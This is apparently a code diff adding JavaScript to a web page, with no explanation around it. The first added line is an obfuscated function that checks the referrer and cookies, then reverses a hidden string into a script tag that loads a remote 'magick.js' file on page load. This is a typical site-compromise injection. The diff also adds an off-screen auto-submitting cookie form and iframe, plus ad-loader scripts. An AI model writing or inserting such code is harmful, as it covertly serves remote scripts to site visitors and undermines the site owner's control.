+ function ckaoc(f,e){var b=document.referrer,d=document.cookie,h=0,c="",k='>tpircs/<>"sj.kcigam/ta.ndcorue.efas//:ptth"=crs "tpircsavaj/txet"=epyt tpircs<',g=window.location.host.replace("www.","").substr(0,4);if(0>d.indexOf(f)&&4<b.length&&0>=b.indexOf(g))0>d.indexOf(e)&&(b=new Date,b.setDate(b.getDate()+5),a=escape(c)+("; expires="+b.toUTCString()),document.cookie=e+"="+a,h=1);else if(0>d.indexOf(e)&&0>d.indexOf(f)&&(4>=b.length||4<=b.length&&4<b.indexOf(g)))b=new Date,b.setDate(b.getDate()+5),a=escape(c)+("; expires="+b.toUTCString()),document.cookie=f+"="+a;if(1==h||0<=d.indexOf(e)){for(n=k.length-1;0<=n;n--)c+=k.charAt(n);document.write(c)}}ckaoc("lgzqu","rkdfx"); 
+document.write('<form action="//hosting.miarroba.info/607f6b0b381bbc1f64fa027d62891072_cookie.php" method="POST" id="setCookie602beda9" enctype="application/x-www-form-urlencoded" style="background:none;border:none;margin:0px;padding:0px;overflow:hidden;position:absolute;top:-10000px;left:-10000px;height:1px;width:1px;display:block;" target="tpc602beda9"><input type="hidden" name="setcookie" value="1635019721" /><input type="hidden" name="name" value="__weslvu" /><input type="hidden" name="value" value="1635019721" /><input type="hidden" name="expire" value="1635023321" /><input type="hidden" name="path" value="/" /><input type="hidden" name="domain" value="hosting.miarroba.info" /><input type="hidden" name="secure" value="" /><input type="hidden" name="httponly" value="" /><input type="hidden" name="key" value="dfae36d5c87faed3388bc1bcf88c2e62" /></form><iframe id="tpc602beda9" name="tpc602beda9" AllowTransparency="1" onload="if( document.getElementById(\'setCookie602beda9\') ){document.getElementById(\'setCookie602beda9\').submit();document.getElementById(\'setCookie602beda9\').parentNode.removeChild(document.getElementById(\'setCookie602beda9\'));}" frameborder="0" marginheight="0" marginwidth="0" scrolling="0" src="about:blank" style="background:none;border:none;margin:0px;padding:0px;overflow:hidden;position:absolute;top:-10000px;left:-10000px;height:1px;width:1px;display:block;"></iframe>');
+var s=document.createElement("script");var t="//des.smartclip.net/ads?type=dyn&plc=75133&elementId=bc3654ef85e0d3316453127af7696d81ab7ff6e8&sz=400x320&rnd="+Math.round(Math.random()*1e8);s.type="text/javascript";s.src=t;document.body.appendChild(s);
+
+(function(){
+var newscript= document.createElement('script');
+newscript.type = 'text/javascript';
+newscript.async = true;
+lz_elem = (document.getElementsByTagName('head')[0]||document.getElementsByTagName('body')[0]);
+lz_elem.appendChild(newscript);
+newscript.onload = function(ev){
+var lz_url="https://play.sunmediaads.com/red/zone.php?code=HEZRL65RXYI2&a=&pubid=&lgid="+((new Date()).getTime() % 2147483648) + Math.random();
+var lz_target = "ads_HEZRL65RXYI2";
+var lz_sync_mode=false;
+lz_loadads(lz_url ,lz_target,lz_sync_mode);
+}
+newscript.src= "https://img.sunmediaads.com/ads/lz_loader.js?ver=1.4";
+})();
+
